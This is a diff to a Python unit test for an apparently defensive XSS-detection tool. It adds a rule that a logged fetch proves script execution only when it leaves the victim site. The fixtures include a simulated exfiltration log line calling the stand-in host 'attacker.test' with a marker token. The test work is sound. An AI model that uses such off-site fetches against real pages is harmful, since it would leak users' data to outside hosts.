@@ -504,8 +504,11 @@ class BrowserProofTests(unittest.TestCase):
     def test_dialog_and_exfil_are_proof(self):
         import xf_browser
         self.assertTrue(xf_browser._exec_logs(["confirm:zq123"], "zq123"))
+        # A fetch only proves execution when it leaves the page's site.
         self.assertTrue(xf_browser._exec_logs(
-            ["fetch:https://attacker.test/c?zq123"], "zq123"))
+            ["fetch:https://attacker.test/c?zq123"], "zq123", "victim.test"))
+        self.assertFalse(xf_browser._exec_logs(
+            ["fetch:https://victim.test/api?q=zq123"], "zq123", "victim.test"))
 
 
 class SessionTests(unittest.TestCase):
